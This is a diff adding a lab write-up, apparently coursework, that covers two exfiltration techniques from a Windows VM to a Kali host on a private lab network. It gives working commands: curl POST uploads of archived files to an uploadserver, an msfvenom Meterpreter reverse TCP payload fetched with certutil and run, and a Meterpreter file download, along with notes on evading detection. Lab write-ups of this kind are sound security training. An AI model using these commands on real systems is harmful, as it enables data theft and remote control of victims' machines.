@@ -301,3 +301,83 @@ Tech Journal submissions question
 
 # Task 4
 
+## Method 1: HTTP POST via upload server
+
+HTTP POST exfiltration sends files from the victim machine to the attackers C2 server disguised as normal web upload traffic. Uploadserver is a Python Based HTTP server that accepts file uploads via POST requests.
+
+First, on Kali
+
+```
+pipx instal uploadserver
+uploadserver 8080 --bind 10.0.17.67`
+
+Exfiltration from Windows
+
+```
+curl.exe -X POST http://10.0.17.67:8080/upload -F "files=@C:\temp\output_7zip.7z"
+curl.exe -X POST http://10.0.17.67:8080/upload -F "files=@C:\temp\output_tar.tar"
+curl.exe -X POST http://10.0.17.67:8080/upload -F "files=@C:\temp\output_powershell.zip"
+```
+
+Verification 
+
+```
+ls -la ~/Desktop/
+7z x ~/Desktop/output_7zip.7z -o/home/champuser/Desktop/http_extracted/ -y
+cat /home/champuser/Desktop/http_extracted/01_whoami.txt
+```
+
+This is able to evade detection because HTTP POST traffic on port 8080 is very hard to differentiate from real web application uploads. Firewalls that only inspect protocol types and port allow it through. Detection requires consistent and in depth inspection or anomoly detection flagging, large outbound POST requests to unknown IPs.
+
+MITRE ATT&CK: T1048.003 — Exfiltration Over Alternative Protocol: Exfiltration Over Unencrypted Non-C2 Protocol
+
+[Video](url)
+
+
+
+# Encrypted Reverse TCP via Meterpreter
+
+
+Meterpreter is a payload that runs entirely in memory on the Windows VM. Once establish, the download command transfers files back to Kali through an encrypted reverse TCP tunnel. The connection originates from Windows calling out to Kali making it look like normal outbound traffic.
+
+
+Firstly, on Kali
+
+`msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.67 LPORT=4445 -f exe -o /tmp/payload.exe`
+
+Start a regular listener on Kali, as done before
+
+``` 
+msfconsole
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST 10.0.17.67
+set LPORT 4445
+run
+```
+
+Deliver and run the payload on Windows
+
+`certutil.exe -urlcache -split -f "http://10.0.17.67:9000/payload.exe" C:\temp\payload.exe
+C:\temp\payload.exe`
+
+
+Exfiltrate it with Meterpreter 
+
+`download C:/temp/output_tar.tar /tmp/exfil/meterpreter_received.tar`
+
+Verify with Kali
+
+```
+mkdir /tmp/exfil/meterpreter_extracted
+tar -xf /tmp/exfil/meterpreter_received.tar -C /tmp/exfil/meterpreter_extracted/
+cat /tmp/exfil/meterpreter_extracted/01_whoami.txt
+```
+
+How it evades detection
+
+All Meterpreter traffic is encrypted, so to a network monitor, it looks like an outbound connection from Windows to an external IP on a high port. Many environments allow this by default. No recongnizeable file transfer protocol is used and the payload runs entirely leaving no binary on disk after execution.
+
+MITRE ATT&CK: T1041 — Exfiltration Over C2 Channel
+
+[Video](url)
